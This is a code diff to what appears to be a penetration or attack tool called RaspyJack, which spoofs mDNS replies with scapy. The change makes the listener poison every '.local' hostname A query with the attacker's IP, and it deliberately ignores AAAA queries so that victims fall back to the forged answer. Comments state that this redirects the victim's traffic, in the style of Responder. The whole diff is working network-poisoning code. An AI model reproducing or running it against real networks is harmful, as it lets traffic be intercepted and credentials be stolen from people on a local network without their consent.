@@ -116,33 +116,27 @@ def _enabled_service_names():
         return {s["name"] for s in service_state if s["enabled"]}
 
 
-def _craft_mdns_response(qname, spoofed_ip):
-    """Build an mDNS response packet for the given query name."""
-    pkt = (
-        IP(dst=MDNS_ADDR, ttl=255)
-        / UDP(sport=MDNS_PORT, dport=MDNS_PORT)
-        / DNS(
-            qr=1,  # response
-            aa=1,  # authoritative
-            rd=0,
-            qd=None,
-            an=DNSRR(
-                rrname=qname,
-                type="PTR",
-                rclass=0x8001,  # cache flush + IN
-                ttl=120,
-                rdata=f"RaspyJack.{qname}",
-            ),
-            ar=DNSRR(
-                rrname=f"RaspyJack.{qname.split('.', 1)[1] if '.' in qname else qname}",
-                type="A",
-                rclass=0x8001,
-                ttl=120,
-                rdata=spoofed_ip,
-            ),
+def _craft_mdns_response(qname, spoofed_ip, qtype=1):
+    """Build an mDNS response for a query.
+
+    For an A host query (qtype 1) we answer the hostname itself with our IP,
+    which is what actually redirects the victim's traffic (#119). For a PTR
+    service-discovery query (qtype 12) we point the service record at us.
+    """
+    base = IP(dst=MDNS_ADDR, ttl=255) / UDP(sport=MDNS_PORT, dport=MDNS_PORT)
+    if qtype == 12:  # PTR service discovery
+        return base / DNS(
+            qr=1, aa=1, rd=0, qd=None,
+            an=DNSRR(rrname=qname, type="PTR", rclass=0x8001, ttl=120,
+                     rdata=f"RaspyJack.{qname}"),
+            ar=DNSRR(rrname=f"RaspyJack.{qname.split('.', 1)[1] if '.' in qname else qname}",
+                     type="A", rclass=0x8001, ttl=120, rdata=spoofed_ip),
         )
+    # A host query: answer the queried name with our IP -> traffic redirected.
+    return base / DNS(
+        qr=1, aa=1, rd=0, qd=None,
+        an=DNSRR(rrname=qname, type="A", rclass=0x8001, ttl=120, rdata=spoofed_ip),
     )
-    return pkt
 
 # ---------------------------------------------------------------------------
 # Listener thread
@@ -168,26 +162,31 @@ def _listener_thread():
         if not dns.qd:
             return
 
-        enabled = _enabled_service_names()
+        qtype = getattr(dns.qd, "qtype", 1)
         qname = dns.qd.qname.decode("utf-8", errors="ignore") if isinstance(
             dns.qd.qname, bytes) else str(dns.qd.qname)
 
         with lock:
             queries_seen += 1
 
-        # Check if any enabled service matches
-        matched = False
-        for svc_name in enabled:
-            if svc_name in qname or qname in svc_name:
-                matched = True
-                break
-
-        if not matched:
+        name = qname.rstrip(".")
+        if qtype in (1, 28) and name.endswith(".local"):
+            # Hostname resolution: this is the record that actually redirects the
+            # victim. AAAA (28) is skipped (no IPv6 to offer) so the host falls
+            # back to our A answer. Poison all .local A queries (Responder-style).
+            if qtype == 28:
+                return
+            resp = _craft_mdns_response(qname, my_ip, 1)
+        elif qtype == 12:
+            # Service discovery: only spoof services the user enabled.
+            enabled = _enabled_service_names()
+            if not any(svc in qname or qname in svc for svc in enabled):
+                return
+            resp = _craft_mdns_response(qname, my_ip, 12)
+        else:
             return
 
-        # Send spoofed response
         try:
-            resp = _craft_mdns_response(qname, my_ip)
             send(resp, verbose=False)
             with lock:
                 responses_sent += 1
